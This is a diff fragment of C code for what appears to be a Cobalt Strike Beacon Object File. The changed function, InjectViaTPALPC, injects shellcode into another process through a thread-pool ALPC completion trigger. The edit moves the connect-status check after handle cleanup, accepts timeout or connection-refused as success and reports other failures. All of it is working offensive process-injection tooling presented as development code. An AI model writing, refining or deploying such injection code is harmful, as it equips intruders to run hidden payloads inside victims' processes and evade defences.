@@ -547,16 +547,24 @@ static BOOL InjectViaTPALPC(HANDLE hProcess, LPVOID pShellcode, SIZE_T shellcode
         NULL,              /* InMessageAttributes */
         &timeout);         /* Timeout */
 
-    /* STATUS_TIMEOUT expected (IoCompletion packet already queued before connect returns);
-     * other failure statuses indicate port bind failure and should be checked in production */
-    BeaconPrintf(CALLBACK_OUTPUT,
-        "[*] NtAlpcConnectPort returned 0x%08lx (timeout/refused expected)\n",
-        (unsigned long)status);
-
     if (hClientPort) KERNEL32$CloseHandle(hClientPort);
     KERNEL32$CloseHandle(hAlpcPort);
     KERNEL32$CloseHandle(hTempPort);
     KERNEL32$CloseHandle(hIoCompletion);
+
+    /* STATUS_TIMEOUT and STATUS_PORT_CONNECTION_REFUSED are expected — the
+     * IoCompletion packet is queued before the connect call returns.
+     * Any other failure means the trigger did not fire. */
+    if (!NT_SUCCESS(status) && status != (NTSTATUS)0x00000102L /* STATUS_TIMEOUT */
+                            && status != (NTSTATUS)0xC0000041L /* STATUS_PORT_CONNECTION_REFUSED */) {
+        BeaconPrintf(CALLBACK_ERROR,
+            "[-] NtAlpcConnectPort failed: 0x%08lx\n", (unsigned long)status);
+        return FALSE;
+    }
+
+    BeaconPrintf(CALLBACK_OUTPUT,
+        "[*] NtAlpcConnectPort returned 0x%08lx — ALPC packet queued\n",
+        (unsigned long)status);
 
     return TRUE;
 }
